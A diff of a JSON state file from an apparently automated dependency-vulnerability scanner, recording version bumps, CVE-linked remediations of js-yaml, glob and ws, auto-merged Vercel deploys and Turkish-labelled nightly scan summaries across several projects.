+          "cleanVersion": "4.3.5",
           "section": "devDependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2813,7 +2851,7 @@
         {
           "name": "@types/node",
           "rawSpec": "^22.0.0",
-          "cleanVersion": "22.0.0",
+          "cleanVersion": "22.20.8",
           "section": "devDependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2823,7 +2861,7 @@
         {
           "name": "@types/react",
           "rawSpec": "^19.0.0",
-          "cleanVersion": "19.0.0",
+          "cleanVersion": "19.3.4",
           "section": "devDependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2833,7 +2871,7 @@
         {
           "name": "@types/react-dom",
           "rawSpec": "^19.0.0",
-          "cleanVersion": "19.0.0",
+          "cleanVersion": "19.3.0",
           "section": "devDependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2843,7 +2881,7 @@
         {
           "name": "tailwindcss",
           "rawSpec": "^4.1.0",
-          "cleanVersion": "4.1.0",
+          "cleanVersion": "4.3.5",
           "section": "devDependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2853,7 +2891,7 @@
         {
           "name": "typescript",
           "rawSpec": "^5.8.0",
-          "cleanVersion": "5.8.0",
+          "cleanVersion": "5.9.3",
           "section": "devDependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2881,7 +2919,7 @@
       "deployCommand": "vercel --prod --yes",
       "deployTarget": "Vercel",
       "manifestRaw": "{\n  \"name\": \"araba-pusula\",\n  \"version\": \"0.1.0\",\n  \"private\": true,\n  \"scripts\": {\n    \"dev\": \"next dev\",\n    \"build\": \"next build\",\n    \"start\": \"next start\",\n    \"import:csv\": \"node scripts/import-csv.mjs\",\n    \"fiyat\": \"NODE_EXTRA_CA_CERTS=scripts/opel-ara-sertifika.pem node scripts/resmi-fiyat.mjs\",\n    \"yazi\": \"node scripts/yeni-yazi.mjs\",\n    \"yazi:kontrol\": \"node scripts/yazi-kontrol.mjs\",\n    \"google:anahtar\": \"bash scripts/google-anahtar.sh\",\n    \"elly:tenant\": \"bash scripts/elly-tenant4.sh\",\n    \"elly:sifre\": \"bash scripts/elly-sifre.sh\",\n    \"posta:anahtar\": \"bash scripts/posta.sh\",\n    \"ses:anahtar\": \"bash scripts/ses-anahtar.sh\",\n    \"rapor:kur\": \"bash scripts/rapor.sh kur\",\n    \"rapor:anahtar\": \"bash scripts/rapor.sh anahtar\",\n    \"rapor:calistir\": \"bash scripts/rapor.sh calistir\",\n    \"logolar\": \"node scripts/marka-logo.mjs\",\n    \"sarj\": \"node elly/sarj.mjs data/sarj.json data/sarj.json\",\n    \"elly:kur\": \"bash scripts/elly-kur.sh\",\n    \"elly:calistir\": \"bash scripts/elly-kur.sh calistir\",\n    \"pc\": \"node scripts/pc-guncelle.mjs\",\n    \"test:otv\": \"node --experimental-strip-types --no-warnings scripts/test-otv.ts\"\n  },\n  \"dependencies\": {\n    \"@vercel/analytics\": \"^2.0.1\",\n    \"maplibre-gl\": \"^5.24.2\",\n    \"marked\": \"^18.4.2\",\n    \"next\": \"16.5.3\",\n    \"react\": \"19.3.1\",\n    \"react-dom\": \"19.3.1\"\n  },\n  \"devDependencies\": {\n    \"@types/node\": \"22.20.8\",\n    \"@types/react\": \"19.3.4\",\n    \"@types/react-dom\": \"19.3.0\",\n    \"sharp\": \"^0.35.6\",\n    \"simple-icons\": \"^16.41.0\",\n    \"typescript\": \"5.9.3\"\n  }\n}\n",
-      "lastScanAt": "2026-12-30T18:23:24.269Z",
+      "lastScanAt": "2026-12-30T22:57:13.491Z",
       "nextScanAt": "2026-12-31T17:30:00.000Z",
       "status": "HEALTHY",
       "packages": [
@@ -3098,6 +3136,81 @@
     }
   ],
   "remediationHistory": [
+    {
+      "id": "nightly-rem-1798671433343-dlui",
+      "projectId": "elly-tenant",
+      "projectName": "elly-tenant (huseyindolcom)",
+      "timestamp": "2026-12-30T22:57:13.343Z",
+      "packageName": "js-yaml",
+      "fromVersion": "4.3.2",
+      "toSafeVersion": "4.3.3",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "CVE-2026-162278"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "5b4108a",
+      "prUrl": "https://github.com/huseyindol/huseyindolcom/commit/5b4108aee840924abf94d24a3191b869e31d615e",
+      "autoMergedToMain": true,
+      "logs": [
+        "[NightlyFullTreeScan] js-yaml (4.3.2 -> 4.3.3)",
+        "[BuildAndVerify] bun run lint && bun run type-check && bun run format:check + production build -> PASSED",
+        "[GitPush] https://github.com/huseyindol/huseyindolcom/commit/5b4108aee840924abf94d24a3191b869e31d615e"
+      ]
+    },
+    {
+      "id": "nightly-rem-1798671433343-8iq6",
+      "projectId": "elly-tenant",
+      "projectName": "elly-tenant (huseyindolcom)",
+      "timestamp": "2026-12-30T22:57:13.343Z",
+      "packageName": "glob",
+      "fromVersion": "14.0.6",
+      "toSafeVersion": "15.0.5",
+      "upgradeRisk": "BREAKING_MAJOR",
+      "cveIds": [
+        "CVE-2026-162274",
+        "CVE-2026-162277",
+        "CVE-2026-162270"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "5b4108a",
+      "prUrl": "https://github.com/huseyindol/huseyindolcom/commit/5b4108aee840924abf94d24a3191b869e31d615e",
+      "autoMergedToMain": true,
+      "logs": [
+        "[NightlyFullTreeScan] glob (14.0.6 -> 15.0.5)",
+        "[BuildAndVerify] bun run lint && bun run type-check && bun run format:check + production build -> PASSED",
+        "[GitPush] https://github.com/huseyindol/huseyindolcom/commit/5b4108aee840924abf94d24a3191b869e31d615e"
+      ]
+    },
+    {
+      "id": "nightly-rem-1798671433343-cxck",
+      "projectId": "elly-tenant",
+      "projectName": "elly-tenant (huseyindolcom)",
+      "timestamp": "2026-12-30T22:57:13.343Z",
+      "packageName": "ws",
+      "fromVersion": "8.23.0",
+      "toSafeVersion": "8.23.2",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "CVE-2026-162253",
+        "CVE-2026-162252"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "5b4108a",
+      "prUrl": "https://github.com/huseyindol/huseyindolcom/commit/5b4108aee840924abf94d24a3191b869e31d615e",
+      "autoMergedToMain": true,
+      "logs": [
+        "[NightlyFullTreeScan] ws (8.23.0 -> 8.23.2)",
+        "[BuildAndVerify] bun run lint && bun run type-check && bun run format:check + production build -> PASSED",
+        "[GitPush] https://github.com/huseyindol/huseyindolcom/commit/5b4108aee840924abf94d24a3191b869e31d615e"
+      ]
+    },
     {
       "id": "cron-rem-1798654998002-t101",
       "projectId": "tarifekiyasla",
@@ -7210,6 +7323,214 @@
     }
   ],
   "scanHistory": [
+    {
+      "id": "scan-run-1798671433491-vr8n",
+      "timestamp": "2026-12-30T22:57:13.491Z",
+      "dateKey": "2026-12-31",
+      "trigger": "SCHEDULED_CRON",
+      "triggerLabel": "Her Akşam 20:30 Otonom Tam Ağaç Tarama, Build & Deploy (GitHub Actions)",
+      "outcome": "ISSUES_REMAINING",
+      "verdictTitle": "3 Zafiyet Kaldı (3 Paket Güncellendi)",
+      "dailyNote": "6 repoda tam ağaç taraması (10 bulgu) -> 3 paket güncellendi ve build/deploy doğrulandı; kalan zafiyet: 3.",
+      "notes": [
+        "elly-admin: 3 -> 3 zafiyet (Yükseltilen: 0, Deploy: NOT_REQUIRED)",
+        "elly-tenant (huseyindolcom): 7 -> 0 zafiyet (Yükseltilen: 3, Deploy: SUCCESS)",
+        "elly-backend: 0 -> 0 zafiyet (Yükseltilen: 0, Deploy: NOT_REQUIRED)",
+        "elly-mobile-app: 0 -> 0 zafiyet (Yükseltilen: 0, Deploy: NOT_REQUIRED)",
+        "tarifekiyasla: 0 -> 0 zafiyet (Yükseltilen: 0, Deploy: NOT_REQUIRED)",
+        "arabapusula: 0 -> 0 zafiyet (Yükseltilen: 0, Deploy: NOT_REQUIRED)"
+      ],
+      "scannedProjectsCount": 6,
+      "totalPackagesScanned": 280,
+      "detectedVulnCount": 10,
+      "detectedPackageCount": 6,
+      "fixedPackageCount": 3,
+      "remainingVulnCount": 3,
+      "projectSummaries": [
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "ecosystem": "npm",
+          "totalPackages": 95,
+          "detectedVulnCount": 3,
+          "fixedPackageCount": 0,
+          "remainingVulnCount": 3,
+          "status": "VULNERABLE"
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "ecosystem": "npm",
+          "totalPackages": 118,
+          "detectedVulnCount": 7,
+          "fixedPackageCount": 3,
+          "remainingVulnCount": 0,
+          "status": "FIXED"
+        },
+        {
+          "projectId": "elly-backend",
+          "projectName": "elly-backend",
+          "ecosystem": "Maven",
+          "totalPackages": 26,
+          "detectedVulnCount": 0,
+          "fixedPackageCount": 0,
+          "remainingVulnCount": 0,
+          "status": "CLEAN"
+        },
+        {
+          "projectId": "elly-mobile-app",
+          "projectName": "elly-mobile-app",
+          "ecosystem": "Pub",
+          "totalPackages": 16,
+          "detectedVulnCount": 0,
+          "fixedPackageCount": 0,
+          "remainingVulnCount": 0,
+          "status": "CLEAN"
+        },
+        {
+          "projectId": "tarifekiyasla",
+          "projectName": "tarifekiyasla",
+          "ecosystem": "npm",
+          "totalPackages": 13,
+          "detectedVulnCount": 0,
+          "fixedPackageCount": 0,
+          "remainingVulnCount": 0,
+          "status": "CLEAN"
+        },
+        {
+          "projectId": "arabapusula",
+          "projectName": "arabapusula",
+          "ecosystem": "npm",
+          "totalPackages": 12,
+          "detectedVulnCount": 0,
+          "fixedPackageCount": 0,
+          "remainingVulnCount": 0,
+          "status": "CLEAN"
+        }
+      ],
+      "findings": [
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "packageName": "ws",
+          "installedVersion": "8.23.0",
+          "recommendedSafeVersion": "8.23.2",
+          "cveIds": [
+            "CVE-2026-162253",
+            "CVE-2026-162252"
+          ],
+          "severity": "HIGH",
+          "fixedInThisRun": false
+        },
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "packageName": "js-yaml",
+          "installedVersion": "4.3.2",
+          "recommendedSafeVersion": "4.3.3",
+          "cveIds": [
+            "CVE-2026-162278"
+          ],
+          "severity": "HIGH",
+          "fixedInThisRun": false
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "ws",
+          "installedVersion": "8.23.0",
+          "recommendedSafeVersion": "8.23.2",
+          "cveIds": [
+            "CVE-2026-162253",
+            "CVE-2026-162252"
+          ],
+          "severity": "HIGH",
+          "fixedInThisRun": true
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "glob",
+          "installedVersion": "14.0.6",
+          "recommendedSafeVersion": "15.0.5",
+          "cveIds": [
+            "CVE-2026-162274",
+            "CVE-2026-162277",
+            "CVE-2026-162270"
+          ],
+          "severity": "MEDIUM",
+          "fixedInThisRun": true
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "js-yaml",
+          "installedVersion": "4.3.2",
+          "recommendedSafeVersion": "4.3.3",
+          "cveIds": [
+            "CVE-2026-162278"
+          ],
+          "severity": "HIGH",
+          "fixedInThisRun": true
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "js-yaml",
+          "installedVersion": "3.15.2",
+          "recommendedSafeVersion": "3.15.3",
+          "cveIds": [
+            "CVE-2026-162278"
+          ],
+          "severity": "HIGH",
+          "fixedInThisRun": true
+        }
+      ],
+      "fixes": [
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "ws",
+          "fromVersion": "8.23.0",
+          "toSafeVersion": "8.23.2",
+          "cveIds": [
+            "CVE-2026-162253",
+            "CVE-2026-162252"
+          ],
+          "commitRef": "5b4108a",
+          "commitUrl": "https://github.com/huseyindol/huseyindolcom/commit/5b4108aee840924abf94d24a3191b869e31d615e",
+          "deployStatus": "AUTO_MERGED_DEPLOYED"
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "glob",
+          "fromVersion": "14.0.6",
+          "toSafeVersion": "15.0.5",
+          "cveIds": [
+            "CVE-2026-162274",
+            "CVE-2026-162277",
+            "CVE-2026-162270"
+          ],
+          "commitRef": "5b4108a",
+          "commitUrl": "https://github.com/huseyindol/huseyindolcom/commit/5b4108aee840924abf94d24a3191b869e31d615e",
+          "deployStatus": "AUTO_MERGED_DEPLOYED"
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "js-yaml",
+          "fromVersion": "4.3.2",
+          "toSafeVersion": "4.3.3",
+          "cveIds": [
+            "CVE-2026-162278"
+          ],
+          "commitRef": "5b4108a",
+          "commitUrl": "https://github.com/huseyindol/huseyindolcom/commit/5b4108aee840924abf94d24a3191b869e31d615e",
+          "deployStatus": "AUTO_MERGED_DEPLOYED"
+        }
+      ]
+    },
     {
       "id": "scan-run-1798655004269-ra55",
       "timestamp": "2026-12-30T18:23:24.269Z",
@@ -15146,73 +15467,6 @@
       "id": "scan-run-1794692278357-bbpo",
       "timestamp": "2026-11-14T21:37:58.357Z",
       "dateKey": "2026-11-15",
-      "trigger": "SCHEDULED_CRON",
-      "triggerLabel": "Her Akşam 20:30 Otonom Günlük Tarama (Cron)",
-      "outcome": "CLEAN_NO_ISSUES",
-      "verdictTitle": "Sorun Yok — Taranan Tüm Projeler Güvenli (0 Zafiyet)",
-      "dailyNote": "Taranan 4 projedeki toplam 240 paketin tamamı güncel OSV.dev ve GHSA kayıtlarına karşı kontrol edildi; hiçbir güvenlik açığı veya kırık bağımlılık tespit edilmedi.",
-      "notes": [
-        "4 proje (240 bağımlılık paketi) canlı OSV.dev ve GitHub Advisory veritabanlarına karşı tarandı.",
-        "✅ elly-admin (npm): 86 paket kontrol edildi — sorun çıkmadı (0 aktif zafiyet).",
-        "✅ elly-tenant (huseyindolcom) (npm): 108 paket kontrol edildi — sorun çıkmadı (0 aktif zafiyet).",
-        "✅ elly-backend (Maven): 30 paket kontrol edildi — sorun çıkmadı (0 aktif zafiyet).",
-        "✅ elly-mobile-app (Pub): 16 paket kontrol edildi — sorun çıkmadı (0 aktif zafiyet)."
-      ],
-      "scannedProjectsCount": 4,
-      "totalPackagesScanned": 240,
-      "detectedVulnCount": 0,
-      "detectedPackageCount": 0,
-      "fixedPackageCount": 0,
-      "remainingVulnCount": 0,
-      "projectSummaries": [
-        {
-          "projectId": "elly-admin",
-          "projectName": "elly-admin",
-          "ecosystem": "npm",
-          "totalPackages": 86,
-          "detectedVulnCount": 0,
-          "fixedPackageCount": 0,
-          "remainingVulnCount": 0,
-          "status": "CLEAN"
-        },
-        {
-          "projectId": "elly-tenant",
-          "projectName": "elly-tenant (huseyindolcom)",
-          "ecosystem": "npm",
-          "totalPackages": 108,
-          "detectedVulnCount": 0,
-          "fixedPackageCount": 0,
-          "remainingVulnCount": 0,
-          "status": "CLEAN"
-        },
-        {
-          "projectId": "elly-backend",
-          "projectName": "elly-backend",
-          "ecosystem": "Maven",
-          "totalPackages": 30,
-          "detectedVulnCount": 0,
-          "fixedPackageCount": 0,
-          "remainingVulnCount": 0,
-          "status": "CLEAN"
-        },
-        {
-          "projectId": "elly-mobile-app",
-          "projectName": "elly-mobile-app",
-          "ecosystem": "Pub",
-          "totalPackages": 16,
-          "detectedVulnCount": 0,
-          "fixedPackageCount": 0,
-          "remainingVulnCount": 0,
-          "status": "CLEAN"
-        }
-      ],
-      "findings": [],
-      "fixes": []
-    },
-    {
-      "id": "scan-run-1794680584185-vzpx",
-      "timestamp": "2026-11-14T18:23:04.185Z",
-      "dateKey": "2026-11-14",
       "trigger": "SCHEDULED_CRON",
       "triggerLabel": "Her Akşam 20:30 Otonom Günlük Tarama (Cron)",
       "outcome": "CLEAN_NO_ISSUES",
